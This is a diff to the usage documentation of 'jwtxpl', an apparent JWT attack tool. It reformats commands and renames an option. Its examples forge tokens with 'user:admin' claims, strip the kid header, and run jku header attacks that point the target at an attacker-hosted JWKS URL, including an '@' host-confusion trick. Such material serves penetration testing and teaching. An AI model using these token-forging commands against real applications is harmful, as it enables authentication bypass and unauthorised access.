@@ -17,7 +17,9 @@ And the payload:
 If we want to delete the kid from the header, since we want to use a key we found, we
 will run:
 
-  - jwtxpl \<token\> -a hs256 -p user:admin --remove-from header:kid --key /path/to/key
+  ```console
+  jwtxpl <token> -a hs256 -p user:admin --remove-from header:kid --key /path/to/key
+  ```
 
 Note that there are no restrictions to what you can remove from the token, as long as
 this exists in the token. This means that you could break your own attack. For example
@@ -47,7 +49,9 @@ And the payload:
 If we want to add the jku header, to try a jku header attack, we will run the following
 command:
 
-  - jwtxpl \<token\> -a rs256 -p user:admin --add-into header:jku --jku-basic \<yourURL\>
+  ```console
+  jwtxpl <token> -a rs256 -p user:admin --add-into header:jku --jku-basic <yourURL>
+  ```
 
 As said before, be sure to insert only keys that you are going to use, since if we run the
 previous command, without the --jku-basic option, it will result in the following header:
@@ -78,22 +82,22 @@ we should pass an url like this:
 
 So we will run the command:
 
-  - jwtxpl \<token\> -a rs256 -p foo:bar --jku-basic http://application.com@mydomain.com/.well-known/jwks.json --manual
+  ```console
+  jwtxpl <token> -a rs256 -p foo:bar --jku-basic http://application.com@mydomain.com/.well-known/jwks.json --manual
+  ```
 
 Note that '/.well-known/jwks.json' has been manually appended in the command since
 when --manual is present, the tool won't automatically append it.
 
-### Access Subclaims AKA --complex-payload
+### Access Subclaims
+(use --complex-payload for version before 1.1)
 
-With the -p/--payload option, we can not access subclaims. In order to acheive this,
-the tool provides you the --complex-payload option, that requires a very similar syntax
-to the -p one, formed by key:value pairs where the key is the key of the item you want to
-access, and the value is the new value you want to provide to it. Anyway, in this case, we
-need more than one key in order to access the item, since it's not at the "first level".
-Not only that, but you may need to provide a list of values and not just one string. To do
-that you have to provide a set of keys, separated by a commas, as the key of the key:value pair
-and, a single value, if you need to provide a single one, or a set of values, comma separated,
-if you want the tool insert a list.
+We already seen the --payload option before, and we said that it also can access subclaims.
+The syntax is the same, anyway, in this case, we need more than one key in order to access
+the item, since it's not at the "first level". Not only that, but you may need to provide a
+list of values and not just one string. To do that you have to provide a set of keys, separated
+by a commas, as the key of the key:value pair and, a single value, if you need to provide a
+single one, or a set of values, comma separated, if you want the tool insert a list.
 
 Let's do an example. Assume that we have this payload:
 
@@ -110,13 +114,17 @@ related item is already a list (as in this case is), it will be overriden. So, s
 to pass a list, we have to pass its values as comma separated ones. Finally, the command
 will be:
 
-  - jwtxpl \<token\> -alg hs256 --complex-payload cando,admins:r,w -k /path/to/key
+  ```console
+  jwtxpl <token> -alg hs256 -p cando,admins:r,w -k /path/to/key
+  ```
 
 Notes that if you want to give only write permission, since values are stored in lists,
 you have to pass the single value as a list anyway.
 To do that just pass the value and append a comma to it:
 
-  - jwtxpl \<token\> --alg hs256 --complex-payload cando,admins:w, -k /path/to/key
+  ```console
+  jwtxpl <token> --alg hs256 --payload cando,admins:w, -k /path/to/key
+  ```
 
 Doing that, the tool will know that your value is a list, even if you passed only one.
 
@@ -127,11 +135,15 @@ you can pass. For example if the payload would be:
 
 You should write:
 
-  - jwtxpl \<token\> --alg hs256 --complex-payload actions,cando,admins:r,w -k /path/to/key
+  ```console
+  jwtxpl <token> --alg hs256 -p actions,cando,admins:r,w -k /path/to/key
+  ```
 
 Or, since lists are also indexable:
 
-  - jwtxpl \<token\> --alg hs256 --complex-payload actions,cando,admins,0:w -k /path/to/key
+  ```console
+  jwtxpl \<token\> --alg hs256 -p actions,cando,admins,0:w -k /path/to/key
+  ```
 
 This last command will override the value with index 0 of the list corresponding to the key admins.
 
@@ -152,4 +164,6 @@ where '0' stands for read and '1' stands for write. You can notice that zeros an
 strings. So in order to preserve the original data type, we need to tell the tool to not
 convert them to integers (preceding them with "%"). So the command will be:
 
-  - jwtxpl \<token\> -a hs256 --complex-payload actions,cando,admins:%0,%1 -k /path/to/key
+  ```console
+  - jwtxpl <token> -a hs256 --payload actions,cando,admins:%0,%1 -k /path/to/key
+  ```
